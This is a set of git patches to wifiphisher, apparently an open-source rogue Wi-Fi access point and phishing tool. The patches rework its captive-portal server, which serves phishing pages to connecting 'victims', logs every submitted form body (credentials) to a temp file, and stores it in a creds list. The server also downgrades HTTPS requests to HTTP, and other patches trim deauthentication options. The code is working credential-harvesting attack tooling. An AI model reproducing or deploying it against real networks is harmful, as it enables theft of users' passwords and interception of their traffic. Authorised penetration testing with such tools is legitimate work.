@@ -1,0 +1,699 @@
+From 06a857ec52e4174424509957fe62fa15a72407e3 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sat, 18 Mar 2017 20:40:12 +1100
+Subject: [PATCH 01/15] Allow victim to navigate within scenario folder
+ (flexible redirection)
+
+Easier to make new scenarios
+
+Original issue https://github.com/wifiphisher/wifiphisher/issues/463
+
+This needs to be reviewed, so I won't submit a PR before it has. @sophron @blackHatMonkey
+
+I feel like:
+
+    ...the user should only be able to navigate to HTML/HTM files.
+    ...arbitrary code might be able to be injected this way (might need escaping)
+    ...a lot of code can become redundant with these changes, not sure exactly what
+    ...all post request could be logged, including the input's name, this would save us from having to edit the scenarios
+---
+ wifiphisher/common/phishinghttp.py | 18 +++++++++++++++---
+ 1 file changed, 15 insertions(+), 3 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index bdf83ecd..19884980 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -1,6 +1,7 @@
+ #pylint: skip-file
+ import tornado.ioloop
+ import tornado.web
++import os.path
+ import logging
+ hn = logging.NullHandler()
+ hn.setLevel(logging.DEBUG)
+@@ -22,10 +23,21 @@ def get(self, url):
+ class ShowPhishingPageHandler(tornado.web.RequestHandler):
+ 
+     def get(self, url):
++        client_request = self.request.path[1:]
+         try:
+-            if "/" in url:
+-                self.redirect("/index")
+-            self.render("index.html", **template.get_context())
++            if self.request.path == "/":
++                if os.path.exists(template.get_path() + "index.html"):
++                    self.render("index.html", **template.get_context())
++                elif os.path.exists(template.get_path() + "index.htm"):
++                    self.render("index.htm", **template.get_context())
++            else:
++                if os.path.exists(template.get_path() + client_request):
++                    self.render(client_request, **template.get_context())
++                else:
++                    if os.path.exists(template.get_path() + "index.html"):
++                        self.render("index.html", **template.get_context())
++                    elif os.path.exists(template.get_path() + "index.htm"):
++                        self.render("index.htm", **template.get_context())
+             wifi_webserver_tmp = "/tmp/wifiphisher-webserver.tmp"
+             with open(wifi_webserver_tmp, "a+") as log_file:
+                 log_file.write('[' + T + '*' + W + '] ' + O + "GET" + W + " request from " + T +
+
+From dea3094a6cb0d4ab5a54978a628404dd00b8098b Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sun, 19 Mar 2017 13:01:52 +1100
+Subject: [PATCH 02/15] Update phishinghttp.py
+
+Removed seemingly redundant code.
+
+This basically merges this PR with this one: https://github.com/wifiphisher/wifiphisher/pull/527
+---
+ wifiphisher/common/phishinghttp.py | 39 ++++++++++++------------------
+ 1 file changed, 16 insertions(+), 23 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 19884980..3b2865e1 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -48,37 +48,30 @@ def get(self, url):
+         except:
+             pass
+ 
+-
+-class ReceiveCredsHandler(tornado.web.RequestHandler):
+-
+-    def post(self):
+-        self.redirect("/loading")
+-        wifi_webserver_tmp = "/tmp/wifiphisher-webserver.tmp"
+-        with open(wifi_webserver_tmp, "a+") as log_file:
+-            log_file.write('[' + T + '*' + W + '] ' + O + "POST " +
+-                           T + self.request.remote_ip + " " +
+-                           R + repr(self.request.body) +
+-                           W + "\n"
+-                           )
+-            log_file.close()
++    def post(self, url):
++        formData = self.request.body.split('&')
++        formValues = []
++        for i in formData:
++            formValues.append(i.split('='))
++        for i,x in formValues:
++            with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
++                log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T + 
++                               self.request.remote_ip + W + " input[" + G + 
++                               i + W + "] = " + 
++                               R + x + W + 
++                               "\n")
++                log_file.close()
+         global terminate, creds
+-        creds.insert(0, repr(self.request.body))
++        for i,x in formValues:
++            creds.insert(0, repr(i + " = " + x))
+         terminate = True
+ 
+-
+-class ShowLoadingPageHandler(tornado.web.RequestHandler):
+-
+-    def get(self):
+-        self.render("loading.html", **template.get_context())
+-
+-
++        
+ def runHTTPServer(ip, port, ssl_port, t):
+     global template
+     template = t
+     app = tornado.web.Application(
+         [
+-            (r"/post", ReceiveCredsHandler),
+-            (r"/loading", ShowLoadingPageHandler),
+             (r"/(.*)", ShowPhishingPageHandler)
+         ],
+         template_path=template.get_path(),
+
+From cfb1d28be73f9784efbcf30fad87b685b4933cb9 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sun, 19 Mar 2017 13:07:52 +1100
+Subject: [PATCH 03/15] Update phishinghttp.py
+
+More accurate
+---
+ wifiphisher/common/phishinghttp.py | 4 ++--
+ 1 file changed, 2 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 3b2865e1..7a7bfdba 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -20,7 +20,7 @@ def get(self, url):
+         self.redirect("http://10.0.0.1:8080/")
+ 
+ 
+-class ShowPhishingPageHandler(tornado.web.RequestHandler):
++class CaptivePortalHandler(tornado.web.RequestHandler):
+ 
+     def get(self, url):
+         client_request = self.request.path[1:]
+@@ -72,7 +72,7 @@ def runHTTPServer(ip, port, ssl_port, t):
+     template = t
+     app = tornado.web.Application(
+         [
+-            (r"/(.*)", ShowPhishingPageHandler)
++            (r"/(.*)", CaptivePortalHandler)
+         ],
+         template_path=template.get_path(),
+         static_path=template.get_path_static(),
+
+From 038597098eb54cc1c86ae1b77d99813373b37ce9 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sun, 19 Mar 2017 13:14:58 +1100
+Subject: [PATCH 04/15] Update phishinghttp.py
+
+---
+ wifiphisher/common/phishinghttp.py | 3 +--
+ 1 file changed, 1 insertion(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 7a7bfdba..8c83d8dd 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -56,8 +56,7 @@ def post(self, url):
+         for i,x in formValues:
+             with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
+                 log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T + 
+-                               self.request.remote_ip + W + " input[" + G + 
+-                               i + W + "] = " + 
++                               self.request.remote_ip + W + " input[" + G + i + W + "] = " + 
+                                R + x + W + 
+                                "\n")
+                 log_file.close()
+
+From 0c53db7e49a31cea458b527b9bb62b3a24e8eef7 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sun, 19 Mar 2017 13:20:21 +1100
+Subject: [PATCH 05/15] Update phishinghttp.py
+
+---
+ wifiphisher/common/phishinghttp.py | 6 +++---
+ 1 file changed, 3 insertions(+), 3 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 8c83d8dd..acb2fd9a 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -53,11 +53,11 @@ def post(self, url):
+         formValues = []
+         for i in formData:
+             formValues.append(i.split('='))
+-        for i,x in formValues:
++        for inputName,inputValue in formValues:
+             with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
+                 log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T + 
+-                               self.request.remote_ip + W + " input[" + G + i + W + "] = " + 
+-                               R + x + W + 
++                               self.request.remote_ip + W + " input[" + G + inputName + W + 
++                               "] = " + R + inputValue + W + 
+                                "\n")
+                 log_file.close()
+         global terminate, creds
+
+From 875120347f36b5612e2275c9c05cd07c14c95070 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Thu, 23 Mar 2017 02:56:19 +1100
+Subject: [PATCH 06/15] Limit to .html only + log error if index.html is
+ missing
+
+---
+ wifiphisher/common/phishinghttp.py | 7 +++++--
+ 1 file changed, 5 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index acb2fd9a..d9c8ee90 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -28,8 +28,11 @@ def get(self, url):
+             if self.request.path == "/":
+                 if os.path.exists(template.get_path() + "index.html"):
+                     self.render("index.html", **template.get_context())
+-                elif os.path.exists(template.get_path() + "index.htm"):
+-                    self.render("index.htm", **template.get_context())
++                else:
++                    log_file.write('[' + R + '!' + W + '] ' + R + 
++                        "Wifiphisher was unable to answer the request from " + T +
++                               self.request.remote_ip + R + " for " + W + self.request.full_url() +
++                               R + " (scenario is missing index.html)\n")
+             else:
+                 if os.path.exists(template.get_path() + client_request):
+                     self.render(client_request, **template.get_context())
+
+From b2ef433fc2451fa4565f8eed2a8a7e2eae3a6a39 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Thu, 23 Mar 2017 03:05:38 +1100
+Subject: [PATCH 07/15] Made variables more consistent and readable
+
+---
+ wifiphisher/common/phishinghttp.py | 22 +++++++++++-----------
+ 1 file changed, 11 insertions(+), 11 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index d9c8ee90..86e47d78 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -32,7 +32,7 @@ def get(self, url):
+                     log_file.write('[' + R + '!' + W + '] ' + R + 
+                         "Wifiphisher was unable to answer the request from " + T +
+                                self.request.remote_ip + R + " for " + W + self.request.full_url() +
+-                               R + " (scenario is missing index.html)\n")
++                               R + " (scenario is missing index.html)" + W + "\n")
+             else:
+                 if os.path.exists(template.get_path() + client_request):
+                     self.render(client_request, **template.get_context())
+@@ -52,20 +52,20 @@ def get(self, url):
+             pass
+ 
+     def post(self, url):
+-        formData = self.request.body.split('&')
+-        formValues = []
+-        for i in formData:
+-            formValues.append(i.split('='))
+-        for inputName,inputValue in formValues:
++        form_data = self.request.body.split('&')
++        form_values = []
++        for this_form_data in form_data:
++            form_values.append(this_form_data.split('='))
++        for input_name,input_value in form_values:
+             with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
+-                log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T + 
+-                               self.request.remote_ip + W + " input[" + G + inputName + W + 
+-                               "] = " + R + inputValue + W + 
++                log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T +
++                               self.request.remote_ip + G + input_name + W + 
++                               " : " + R + input_value + W + 
+                                "\n")
+                 log_file.close()
+         global terminate, creds
+-        for i,x in formValues:
+-            creds.insert(0, repr(i + " = " + x))
++        for input_name,input_value in form_values:
++            creds.insert(0, repr(input_name + " = " + input_value))
+         terminate = True
+ 
+         
+
+From 7eef4214daefef6a93e46ba75007d94852de0e6f Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Thu, 23 Mar 2017 03:09:37 +1100
+Subject: [PATCH 08/15] Made variable more readable (this_form_data became
+ each_form_data)
+
+---
+ wifiphisher/common/phishinghttp.py | 4 ++--
+ 1 file changed, 2 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 86e47d78..ee43bc3e 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -54,8 +54,8 @@ def get(self, url):
+     def post(self, url):
+         form_data = self.request.body.split('&')
+         form_values = []
+-        for this_form_data in form_data:
+-            form_values.append(this_form_data.split('='))
++        for each_form_data in form_data:
++            form_values.append(each_form_data.split('='))
+         for input_name,input_value in form_values:
+             with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
+                 log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T +
+
+From 9222902a1dcc9bb5670932999c977628cde486ff Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Sun, 19 Mar 2017 14:11:28 -0400
+Subject: [PATCH 09/15] Fixes UnicodeDecoderError for some ESSIDs
+
+---
+ wifiphisher/pywifiphisher.py | 3 +++
+ 1 file changed, 3 insertions(+)
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index c03abf7a..85117293 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -24,6 +24,9 @@
+ import wifiphisher.common.firewall as firewall
+ import wifiphisher.common.accesspoint as accesspoint
+ 
++# Fixes UnicodeDecodeError for ESSIDs
++reload(sys)
++sys.setdefaultencoding('utf8')
+ 
+ VERSION = "1.2GIT"
+ args = 0
+
+From c2181e61c52f9f7733eaa400500cadb008f60e20 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Tue, 21 Mar 2017 13:04:08 -0400
+Subject: [PATCH 10/15] feat(pywifiphisher):remove skip argument
+
+This patch will remove the skip argument from the command line
+argument section of wifiphisher. It is removed because it is
+deprecated and no longer applies.
+---
+ wifiphisher/pywifiphisher.py | 14 +++++---------
+ 1 file changed, 5 insertions(+), 9 deletions(-)
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 85117293..c89cb291 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -37,11 +37,7 @@
+ def parse_args():
+     # Create the arguments
+     parser = argparse.ArgumentParser()
+-    parser.add_argument(
+-        "-s",
+-        "--skip",
+-        help="Skip deauthing this MAC address. Example: -s 00:11:BB:33:44:AA"
+-    )
++
+     parser.add_argument(
+         "-jI",
+         "--jamminginterface",
+@@ -548,7 +544,7 @@ def stop(self):
+ 
+         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
+             os.remove('/tmp/wifiphisher-webserver.tmp')
+-     
++
+         print '[' + R + '!' + W + '] Closing'
+         sys.exit(0)
+ 
+@@ -692,13 +688,13 @@ def start(self):
+         # mode for network discovery before (e.g. when --nojamming is enabled).
+         self.network_manager.set_interface_mode(ap_iface, "managed")
+         # Start AP
+-        self.access_point.set_interface(ap_iface.get_name())        
++        self.access_point.set_interface(ap_iface.get_name())
+         self.access_point.set_channel(channel)
+         self.access_point.set_essid(essid)
+         if args.presharedkey:
+-            self.access_point.set_psk(args.presharedkey)              
++            self.access_point.set_psk(args.presharedkey)
+         if args.internetinterface:
+-            self.access_point.set_internet_interface(args.presharedkey)              
++            self.access_point.set_internet_interface(args.presharedkey)
+         print '[' + T + '*' + W + '] Starting the fake access point...'
+         try:
+             self.access_point.start()
+
+From 29a50686457ddbda65bada8e17363cea78bc2818 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Tue, 21 Mar 2017 13:29:21 -0400
+Subject: [PATCH 11/15] feat(pywifiphisher):remove directedonly argument
+
+This patch will remove the directedonly argument from the command
+line argument section of wifiphisher. It is deprecated and no
+longer applies.
+---
+ wifiphisher/pywifiphisher.py | 8 +-------
+ 1 file changed, 1 insertion(+), 7 deletions(-)
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index c89cb291..433b7b4d 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -75,13 +75,7 @@ def parse_args():
+               "packets to the AP: -dP 2"
+               )
+     )
+-    parser.add_argument(
+-        "-d",
+-        "--directedonly",
+-        help=("Skip the deauthentication packets to the broadcast address of" +
+-              "the access points and only send them to client/AP pairs"
+-              ),
+-        action='store_true')
++
+     parser.add_argument(
+         "-nJ",
+         "--nojamming",
+
+From cc0720173650ee6ddf61d76a7ff231fe971674c4 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Tue, 21 Mar 2017 14:35:14 -0400
+Subject: [PATCH 12/15] docs(README):remove deprecated arguments
+
+This patch will remove all the deprecated command line arguments
+that previous patches have removed.
+---
+ README.md | 4 ----
+ 1 file changed, 4 deletions(-)
+
+diff --git a/README.md b/README.md
+index 7e107fb8..f0dc38b9 100644
+--- a/README.md
++++ b/README.md
+@@ -81,12 +81,8 @@ Following are all the options along with their descriptions (also available with
+ | Short form | Long form | Explanation |
+ | :----------: | :---------: | :-----------: |
+ |-h | --help| show this help message and exit |
+-|-s SKIP| --skip SKIP|	Skip deauthing this MAC address. Example: -s 00:11:BB:33:44:AA|
+ |-jI JAMMINGINTERFACE| --jamminginterface JAMMINGINTERFACE|	Manually choose an interface that supports monitor mode for deauthenticating the victims. Example: -jI wlan1|
+ |-aI APINTERFACE| --apinterface APINTERFACE|	Manually choose an interface that supports AP mode for spawning an AP. Example: -aI wlan0|
+-|-t TIMEINTERVAL| --timeinterval TIMEINTERVAL|	Choose the time interval between DEAUTH packets being sent|
+-|-dP DEAUTHPACKETS| --deauthpackets DEAUTHPACKETS|	Choose the number of packets to send in each deauth burst. Default value is 1; 1 packet to the client and 1 packet to the AP. Send 2 deauth packets to the client and 2 deauth packets to the AP: -dP 2|
+-|-d| --directedonly|	Skip the deauthentication packets to the broadcast address of the access points and only send them to client/AP pairs|
+ |-nJ| --nojamming|	Skip the deauthentication phase. When this option is used, only one wireless interface is required|
+ |-e ESSID| --essid ESSID|	Enter the ESSID of the rogue Access Point. This option will skip Access Point selection phase. Example: --essid 'Free WiFi'|
+ |-p PHISHINGSCENARIO| --phishingscenario PHISHINGSCENARIO	|Choose the phishing scenario to run.This option will skip the scenario selection phase. Example: -p firmware_upgrade|
+
+From 0e3d247fdb4d56657515511f33c4519d387f8712 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Tue, 21 Mar 2017 13:13:30 -0400
+Subject: [PATCH 13/15] feat(pywifiphisher):remove timeinterval argument
+
+This patch will remove the timeinterval argument from the command
+line argument section of wifiphisher. It is deprecated and no
+longer applies.
+---
+ wifiphisher/pywifiphisher.py | 6 +-----
+ 1 file changed, 1 insertion(+), 5 deletions(-)
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 433b7b4d..1fbeb9d0 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -61,11 +61,7 @@ def parse_args():
+               "Example: -iI ppp0"
+               )
+     )
+-    parser.add_argument(
+-        "-t",
+-        "--timeinterval",
+-        help=("Choose the time interval between DEAUTH packets being sent")
+-    )
++
+     parser.add_argument(
+         "-dP",
+         "--deauthpackets",
+
+From dcb7211c190da7c9a4e90c7ee6294aeb18f080d2 Mon Sep 17 00:00:00 2001
+From: Brian Smith <brian.smith@riseup.net>
+Date: Wed, 22 Mar 2017 15:28:28 -0400
+Subject: [PATCH 14/15] fix(phishinghttp):fix issue with html encoding
+
+This patches fixes the issue where special characters such as @%$
+would be returned as html encoded. Now they will be decoded so
+they would show it's entended character.
+
+issue #504
+---
+ wifiphisher/common/phishinghttp.py | 2 ++
+ 1 file changed, 2 insertions(+)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index ee43bc3e..95f322b4 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -64,8 +64,10 @@ def post(self, url):
+                                "\n")
+                 log_file.close()
+         global terminate, creds
++
+         for input_name,input_value in form_values:
+             creds.insert(0, repr(input_name + " = " + input_value))
++
+         terminate = True
+ 
+         
+
+From 61b5104084e4b28373e3ea9a857156ee28e00587 Mon Sep 17 00:00:00 2001
+From: "If all are one, what does one mean with eye?" <laozi999@stromox.com>
+Date: Sat, 25 Mar 2017 19:26:15 +1100
+Subject: [PATCH 15/15] feat(phishinghttp): allow more than one page to display
+
+Loosen the restriction on what the templates could display. The
+templates can now safely display more than one page to create a better
+experience. Both get and post methods have been refactored and
+therefore are much simpler and easier to read.
+---
+ wifiphisher/common/phishinghttp.py | 101 +++++++++++++++--------------
+ wifiphisher/pywifiphisher.py       |  11 ----
+ 2 files changed, 51 insertions(+), 61 deletions(-)
+
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index 95f322b4..e7b6254f 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -1,4 +1,3 @@
+-#pylint: skip-file
+ import tornado.ioloop
+ import tornado.web
+ import os.path
+@@ -16,67 +15,69 @@
+ 
+ class DowngradeToHTTP(tornado.web.RequestHandler):
+ 
+-    def get(self, url):
++    def get(self):
+         self.redirect("http://10.0.0.1:8080/")
+ 
+ 
+ class CaptivePortalHandler(tornado.web.RequestHandler):
+ 
+-    def get(self, url):
+-        client_request = self.request.path[1:]
+-        try:
+-            if self.request.path == "/":
+-                if os.path.exists(template.get_path() + "index.html"):
+-                    self.render("index.html", **template.get_context())
+-                else:
+-                    log_file.write('[' + R + '!' + W + '] ' + R + 
+-                        "Wifiphisher was unable to answer the request from " + T +
+-                               self.request.remote_ip + R + " for " + W + self.request.full_url() +
+-                               R + " (scenario is missing index.html)" + W + "\n")
+-            else:
+-                if os.path.exists(template.get_path() + client_request):
+-                    self.render(client_request, **template.get_context())
+-                else:
+-                    if os.path.exists(template.get_path() + "index.html"):
+-                        self.render("index.html", **template.get_context())
+-                    elif os.path.exists(template.get_path() + "index.htm"):
+-                        self.render("index.htm", **template.get_context())
+-            wifi_webserver_tmp = "/tmp/wifiphisher-webserver.tmp"
+-            with open(wifi_webserver_tmp, "a+") as log_file:
+-                log_file.write('[' + T + '*' + W + '] ' + O + "GET" + W + " request from " + T +
+-                               self.request.remote_ip + W + " for " + self.request.full_url() +
+-                               "\n")
+-                log_file.close()
+-        # Ignore weird requests
+-        except:
+-            pass
+-
+-    def post(self, url):
+-        form_data = self.request.body.split('&')
+-        form_values = []
+-        for each_form_data in form_data:
+-            form_values.append(each_form_data.split('='))
+-        for input_name,input_value in form_values:
+-            with open("/tmp/wifiphisher-webserver.tmp", "a+") as log_file:
+-                log_file.write('[' + T + '*' + W + '] ' + O + "POST" + W + " request from " + T +
+-                               self.request.remote_ip + G + input_name + W + 
+-                               " : " + R + input_value + W + 
+-                               "\n")
+-                log_file.close()
+-        global terminate, creds
+-
+-        for input_name,input_value in form_values:
+-            creds.insert(0, repr(input_name + " = " + input_value))
++    def get(self):
++        """
++        Override the get method
+ 
++        :param self: A tornado.web.RequestHandler object
++        :type self: tornado.web.RequestHandler
++        :return: None
++        :rtype: None
++        """
++
++        requested_file = self.request.path[1:]
++        template_directory = template.get_path()
++
++        # choose the correct file to serve
++        if os.path.isfile(template_directory + requested_file):
++            render_file = requested_file
++        else:
++            render_file = "index.html"
++
++        # load the file
++        file_path = template_directory + render_file
++        self.render(file_path, **template.get_context())
++
++        log_file_path = "/tmp/wifiphisher-webserver.tmp"
++        with open(log_file_path, "a+") as log_file:
++            log_file.write("[{0}*{1}]{2} GET {1} request from {0}{3}{1} for {0}{4}{1}\n".format(
++                T, W, O, self.request.remote_ip, self.request.full_url()))
++
++    def post(self):
++        """
++        Override the post method
++
++        :param self: A tornado.web.RequestHandler object
++        :type self: tornado.web.RequestHandler
++        :return: None
++        :rtype: None
++        """
++
++        global terminate
++        post_data = tornado.escape.url_unescape(self.request.body)
++
++        # log the data
++        log_file_path = "/tmp/wifiphisher-webserver.tmp"
++        with open(log_file_path, "a+") as log_file:
++            log_file.write("[{0}*{1}] {2}POST{1} request from {0}{3}{1} with {0}{4}{1}\n".format(
++                T, W, O, self.request.remote_ip, post_data))
++
++        creds.append(post_data)
+         terminate = True
+ 
+-        
++
+ def runHTTPServer(ip, port, ssl_port, t):
+     global template
+     template = t
+     app = tornado.web.Application(
+         [
+-            (r"/(.*)", CaptivePortalHandler)
++            (r"/.*", CaptivePortalHandler)
+         ],
+         template_path=template.get_path(),
+         static_path=template.get_path_static(),
+@@ -86,7 +87,7 @@ def runHTTPServer(ip, port, ssl_port, t):
+ 
+     ssl_app = tornado.web.Application(
+         [
+-            (r"/(.*)", DowngradeToHTTP)
++            (r"/.*", DowngradeToHTTP)
+         ]
+     )
+     https_server = tornado.httpserver.HTTPServer(ssl_app, ssl_options={
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 1fbeb9d0..bdfb0497 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -61,17 +61,6 @@ def parse_args():
+               "Example: -iI ppp0"
+               )
+     )
+-
+-    parser.add_argument(
+-        "-dP",
+-        "--deauthpackets",
+-        help=("Choose the number of packets to send in each deauth burst. " +
+-              "Default value is 1; 1 packet to the client and 1 packet to " +
+-              "the AP. Send 2 deauth packets to the client and 2 deauth " +
+-              "packets to the AP: -dP 2"
+-              )
+-    )
+-
+     parser.add_argument(
+         "-nJ",
+         "--nojamming",
